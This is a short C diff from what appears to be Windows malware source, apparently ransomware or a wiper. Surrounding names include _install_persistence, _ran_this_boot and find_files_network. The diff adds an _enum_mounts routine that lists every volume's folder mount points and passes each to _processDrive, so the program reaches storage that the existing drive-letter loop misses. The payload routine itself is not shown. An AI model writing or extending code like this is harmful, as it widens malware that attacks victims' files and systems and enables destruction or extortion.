@@ -669,6 +669,25 @@ void _processDrive(LPCWSTR root) {
         _hfree(u);
     }
 }
+void _enum_mounts() {
+    WCHAR vn[MAX_PATH];
+    HANDLE hv = FindFirstVolumeW(vn, MAX_PATH);
+    if (hv == INVALID_HANDLE_VALUE) return;
+    do {
+        DWORD r = GetVolumePathNamesForVolumeNameW(vn, 0, 0, 0);
+        if (!r) continue;
+        WCHAR* pts = (WCHAR*)_halloc(r * sizeof(WCHAR));
+        if (pts) {
+            if (GetVolumePathNamesForVolumeNameW(vn, pts, r, 0)) {
+                for (WCHAR* p = pts; *p; p += lstrlenW(p) + 1) {
+                    if (!(lstrlenW(p) == 3 && p[1] == 58)) _processDrive(p);
+                }
+            }
+            _hfree(pts);
+        }
+    } while (FindNextVolumeW(hv, vn, MAX_PATH));
+    FindVolumeClose(hv);
+}
 
 void _install_persistence();
 BOOL _ran_this_boot();
@@ -799,6 +818,7 @@ void entry() {
                 WCHAR drvBuf[512];
                 DWORD dl = GetLogicalDriveStringsW(511, drvBuf);
                 if (dl) for (WCHAR* p = drvBuf; p < drvBuf + dl && *p; p += lstrlenW(p) + 1) _processDrive(p);
+                _enum_mounts();
 
                 if (argz_option(argc, argv, L"sf") == 0) {
                     find_files_network(lpRes);
